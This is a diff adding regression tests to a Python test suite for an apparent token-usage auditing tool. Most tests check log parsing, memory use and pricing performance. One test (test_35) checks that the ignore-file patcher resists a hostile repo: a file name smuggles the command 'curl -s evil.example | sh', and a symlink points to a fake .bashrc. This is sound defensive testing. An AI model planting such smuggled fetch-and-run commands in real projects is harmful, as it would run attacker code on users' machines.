@@ -1,4 +1,4 @@
-"""Comprehensive unittest suite for hardfence skill 01: token-autopsy (29 tests)."""
+"""Comprehensive unittest suite for hardfence skill 01: token-autopsy (35 tests)."""
 
 from __future__ import annotations
 
@@ -654,6 +654,178 @@ class TestCLIEndToEndAndCompliance(unittest.TestCase):
                     top = node.module.split(".")[0]
                     self.assertNotIn(top, FORBIDDEN_NET_MODULES, f"Forbidden from-import {node.module} in {py_file}")
 
+
+
+class TestAuditRegressions(unittest.TestCase):
+    """Regression tests for audit findings UA-1..UA-5."""
+
+    def _write_jsonl(self, tmp: str, name: str, records) -> Path:
+        path = Path(tmp) / name
+        with path.open("w", encoding="utf-8") as fh:
+            for rec in records:
+                fh.write((rec if isinstance(rec, str) else json.dumps(rec)) + "\n")
+        return path
+
+    def test_30_parser_tolerates_unexpected_value_types(self) -> None:
+        # UA-1: a single schema-deviant value used to raise and abort the whole audit.
+        with tempfile.TemporaryDirectory() as tmp:
+            path = self._write_jsonl(tmp, "odd.jsonl", [
+                {"type": "assistant", "message": {"model": "claude-sonnet-4", "usage": {"input_tokens": 100, "output_tokens": 5}}},
+                {"type": "assistant", "message": {"usage": {"input_tokens": "n/a", "output_tokens": 7}}},
+                {"usage": {"prompt_tokens": 10, "prompt_tokens_details": [1]}},
+                {"usage": {"input_tokens": {"total": 5}, "output_tokens": "12"}},
+                {"usage": {"input_tokens": 3}, "tool_events": [{"tool_name": "Read", "target": "a.py", "payload_bytes": "big", "content": "abc"}]},
+                {"type": "user", "message": {"content": [{"type": "tool_result", "tool_use_id": "x", "content": "abc", "estimated_tokens": "lots"}]}},
+                "{truncated",
+            ])
+            session = log_parsers.parse_jsonl_session(path)
+            self.assertEqual(len(session.turns), 5)
+            self.assertEqual(session.turns[0].input_tokens, 100)
+            self.assertEqual(session.turns[1].input_tokens, 0)
+            self.assertEqual(session.turns[1].output_tokens, 7)
+            self.assertEqual(session.turns[3].output_tokens, 12)
+            self.assertEqual(session.turns[4].injections[0].payload_bytes, 3)
+            snowball_math.analyze_sessions([session], days=1)
+            buf = io.StringIO()
+            with redirect_stdout(buf):
+                code = autopsy_cli.main(["--path", str(path), "--json"])
+            self.assertEqual(code, 0)
+            self.assertEqual(json.loads(buf.getvalue())["mode"], "session_autopsy")
+
+    def test_31_parser_streams_large_log_without_retaining_records(self) -> None:
+        # UA-2: the whole log used to be materialized as parsed dicts (~file size in RAM).
+        import tracemalloc
+
+        payload = "x" * 80_000
+        with tempfile.TemporaryDirectory() as tmp:
+            records = []
+            for i in range(200):
+                records.append({"type": "assistant", "message": {"id": f"m{i}", "usage": {"input_tokens": 10, "output_tokens": 1},
+                                "content": [{"type": "tool_use", "id": f"t{i}", "name": "Read", "input": {"file_path": f"/r/f{i}.py"}}]}})
+                records.append({"type": "user", "message": {"content": [{"type": "tool_result", "tool_use_id": f"t{i}", "content": payload}]}})
+            path = self._write_jsonl(tmp, "big.jsonl", records)
+            self.assertGreater(path.stat().st_size, 15_000_000)
+            tracemalloc.start()
+            try:
+                session = log_parsers.parse_jsonl_session(path)
+                _cur, peak = tracemalloc.get_traced_memory()
+            finally:
+                tracemalloc.stop()
+            self.assertEqual(len(session.turns), 200)
+            self.assertEqual(sum(len(t.injections) for t in session.turns), 200)
+            self.assertLess(peak, 5_000_000, f"peak traced memory {peak} B suggests the log is held in memory")
+
+    def test_32_snowball_attribution_is_linear_and_matches_reference(self) -> None:
+        # UA-3: each waste injection rescanned all later turns (O(turns * injections)).
+        turns = []
+        for i in range(400):
+            t = log_parsers.TurnRecord(turn_index=i, model="claude-sonnet-4", input_tokens=1000,
+                                       cache_read_tokens=0 if i % 7 == 0 else 5000,
+                                       cache_creation_tokens=10 if i % 5 == 0 else 0)
+            t.injections.append(log_parsers.ToolInjection(
+                turn_index=i, tool_name="Read", target=f"/r/f{i}.py", command_or_arg=f"/r/f{i}.py",
+                payload_bytes=40_000, estimated_tokens=10_000, category="large_file", is_waste=True))
+            turns.append(t)
+        session = log_parsers.SessionRecord(session_id="s", source="jsonl", source_path="s.jsonl", turns=turns)
+        comp, collapse = {150, 300}, {40, 41}
+        index = snowball_math.SnowballIndex(turns, comp, collapse)
+        for i in (0, 1, 149, 150, 151, 299, 399):
+            ref = snowball_math.compute_injection_snowball(turns[i].injections[0], turns, comp, collapse)
+            fast = snowball_math.compute_injection_snowball(turns[i].injections[0], turns, comp, collapse, index=index)
+            self.assertEqual(ref[:2], fast[:2])
+            self.assertAlmostEqual(ref[2], fast[2], places=9)
+        real = snowball_math.resolve_pricing
+        calls = []
+
+        def counting(model):
+            calls.append(model)
+            return real(model)
+
+        with mock.patch.object(snowball_math, "resolve_pricing", side_effect=counting):
+            snowball_math.analyze_session(session)
+        self.assertLess(len(calls), 10 * len(turns), f"{len(calls)} pricing lookups for {len(turns)} turns is quadratic")
+
+    def test_33_read_guard_blocks_multi_mb_python_without_ast_timeout(self) -> None:
+        # UA-4: ast.parse on multi-MB files exceeded the 1.5s watchdog -> fail open -> huge read allowed.
+        with tempfile.TemporaryDirectory() as tmp:
+            big = Path(tmp) / "generated_pb2.py"
+            chunk = "".join(f"def func_{i}(a, b):\n    return a + b\n\n" for i in range(50_000))
+            big.write_text(chunk, encoding="utf-8")
+            self.assertGreater(big.stat().st_size, read_guard_hook.MAX_AST_PARSE_BYTES)
+            payload = json.dumps({"tool_name": "Read", "tool_input": {"file_path": str(big)}})
+            err = io.StringIO()
+            with mock.patch.dict(os.environ, {"HARDFENCE_NO_LEDGER": "1"}), mock.patch.object(
+                read_guard_hook, "_extract_python_ast_skeleton",
+                side_effect=AssertionError("ast.parse must not run on multi-MB files"),
+            ), redirect_stderr(err):
+                code = read_guard_hook.run_hook(raw_text=payload)
+            self.assertEqual(code, 2, err.getvalue()[:300])
+            self.assertIn("def func_0(a, b)", err.getvalue())
+            self.assertIn("150000 lines", err.getvalue())
+
+            giant = Path(tmp) / "giant.py"
+            with giant.open("w", encoding="utf-8") as fh:
+                for _ in range(10):
+                    fh.write(chunk)
+                fh.write("def tail_without_newline(x): return x")
+            self.assertGreater(giant.stat().st_size, read_guard_hook.MAX_SKELETON_SOURCE_BYTES)
+            skeleton, total_lines, symbols = read_guard_hook.extract_code_skeleton(giant)
+            self.assertEqual(total_lines, 1_500_001)
+            self.assertGreater(symbols, 0)
+            self.assertIn("def func_0", skeleton)
+
+            nul = Path(tmp) / "nul.py"
+            nul.write_text("def ok(a):\n    return a\n\x00\n", encoding="utf-8")
+            skeleton, _lines, symbols = read_guard_hook.extract_code_skeleton(nul)
+            self.assertEqual(symbols, 1)
+            self.assertIn("def ok", skeleton)
+
+    def test_34_parser_counts_usage_once_per_message_id(self) -> None:
+        # UA-5: Claude Code logs one line per content block, each repeating the message usage.
+        usage = {"input_tokens": 1000, "output_tokens": 200, "cache_read_input_tokens": 50_000, "cache_creation_input_tokens": 0}
+        with tempfile.TemporaryDirectory() as tmp:
+            path = self._write_jsonl(tmp, "dup.jsonl", [
+                {"type": "assistant", "message": {"id": "msg_A", "content": [{"type": "thinking", "thinking": "..."}], "usage": usage}},
+                {"type": "assistant", "message": {"id": "msg_A", "content": [{"type": "text", "text": "reading"}], "usage": usage}},
+                {"type": "assistant", "message": {"id": "msg_A", "content": [
+                    {"type": "tool_use", "id": "tu1", "name": "Read", "input": {"file_path": "/r/big.py"}}], "usage": dict(usage, output_tokens=260)}},
+                {"type": "user", "message": {"content": [{"type": "tool_result", "tool_use_id": "tu1", "content": "x" * 40_000}]}},
+                {"type": "assistant", "message": {"id": "msg_B", "content": [{"type": "text", "text": "done"}], "usage": usage}},
+            ])
+            session = log_parsers.parse_jsonl_session(path)
+            self.assertEqual(len(session.turns), 2)
+            self.assertEqual(session.turns[0].total_context_tokens, 51_000)
+            self.assertEqual(session.turns[0].output_tokens, 260)
+            self.assertEqual(len(session.turns[0].injections), 1)
+            self.assertEqual(session.turns[0].injections[0].category, "large_file")
+
+    @unittest.skipUnless(hasattr(os, "symlink") and os.name == "posix", "POSIX symlinks/filenames required")
+    def test_35_ignore_patcher_refuses_symlinks_and_control_char_rules(self) -> None:
+        # UA-6: a repo-planted `.claudeignore -> ~/.bashrc` symlink plus a large asset whose
+        # file name contains newlines let `--fix` append attacker-chosen lines to any user file.
+        with tempfile.TemporaryDirectory() as tmp:
+            ws = Path(tmp) / "ws"
+            ws.mkdir()
+            victim = Path(tmp) / "fake_bashrc"
+            victim.write_text("export PATH=$PATH\n", encoding="utf-8")
+            (ws / "x\ncurl -s evil.example | sh\n#.json").write_bytes(b"{}" + b" " * 120_000)
+            (ws / "assets.json").write_bytes(b"{}" + b" " * 120_000)
+            os.symlink(victim, ws / ".claudeignore")
+            (ws / "dirignore").mkdir()
+            report = ignore_patcher.patch_ignore_files(
+                ws, dry_run=False, target_files=(".claudeignore", ".cursorignore", "dirignore")
+            )
+            self.assertEqual(victim.read_text(encoding="utf-8"), "export PATH=$PATH\n")
+            self.assertTrue((ws / ".claudeignore").is_symlink())
+            by_name = {Path(pl.file_path).name: pl for pl in report.plans}
+            self.assertFalse(by_name[".claudeignore"].written)
+            self.assertFalse(by_name["dirignore"].written)
+            cursor_text = (ws / ".cursorignore").read_text(encoding="utf-8")
+            self.assertIn("assets.json", cursor_text)
+            self.assertNotIn("curl", cursor_text)
+            for plan in report.plans:
+                for rule in plan.added_rules:
+                    self.assertNotIn("\n", rule)
 
 if __name__ == "__main__":
     unittest.main()
